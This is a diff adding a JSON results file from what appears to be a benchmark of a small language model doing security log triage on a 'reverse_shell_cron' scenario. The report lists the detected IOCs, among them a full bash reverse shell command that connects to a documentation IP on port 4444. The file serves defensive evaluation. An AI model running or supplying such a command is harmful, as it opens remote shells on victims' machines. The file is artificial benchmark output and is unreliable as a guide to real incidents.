@@ -1,0 +1,162 @@
+{
+  "fingerprint": "76ac985e4b60",
+  "backend": "ollama",
+  "model": "qwen2.5:7b",
+  "mode": "triage",
+  "triage_prompt": "t2",
+  "partial": false,
+  "overview": true,
+  "enrich": true,
+  "overall": {
+    "balanced_accuracy": null,
+    "runs": 1,
+    "malicious_recall": 1.0,
+    "grounded_recall": 1.0,
+    "benign_false_alarm_rate": null,
+    "finding_precision": 1.0,
+    "evidence_precision": 1.0,
+    "decoy_lines_cited": 0,
+    "step_coverage": 0.3333333333333333,
+    "ioc_recall": 0.75,
+    "ioc_precision": 1.0,
+    "technique_recall": 0.0,
+    "technique_recall_parent": 0.0
+  },
+  "by_scenario": {
+    "reverse_shell_cron": {
+      "balanced_accuracy": null,
+      "runs": 1,
+      "malicious_recall": 1.0,
+      "grounded_recall": 1.0,
+      "benign_false_alarm_rate": null,
+      "finding_precision": 1.0,
+      "evidence_precision": 1.0,
+      "decoy_lines_cited": 0,
+      "step_coverage": 0.3333333333333333,
+      "ioc_recall": 0.75,
+      "ioc_precision": 1.0,
+      "technique_recall": 0.0,
+      "technique_recall_parent": 0.0,
+      "verdict_correct": 1.0
+    }
+  },
+  "extras": {
+    "mean_wall_seconds": 0.0,
+    "mean_tool_calls": 0.0,
+    "parse_failures": 0,
+    "invalid_ref_share": 0.0,
+    "ips_not_in_logs": 0,
+    "tool_errors": 0,
+    "recall_with_injection": null,
+    "recall_without_injection": 1.0,
+    "runs_quoting_injection": 0,
+    "backend_errors": 0,
+    "backend_retries": 0,
+    "duplicate_calls": 0
+  },
+  "runs": [
+    {
+      "run_id": "reverse_shell_cron-s0",
+      "scenario": "reverse_shell_cron",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1592,
+      "generated_tokens": 76,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "Cron job attempts reverse shell connection",
+            "evidence": [
+              "syslog:31",
+              "syslog:33",
+              "syslog:34",
+              "syslog:36",
+              "syslog:37",
+              "syslog:39"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "192.0.2.174"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/192.0.2.174/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    }
+  ],
+  "traces": {
+    "reverse_shell_cron-s0": [
+      {
+        "category": "logins",
+        "items": 5,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 3,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ]
+  }
+}
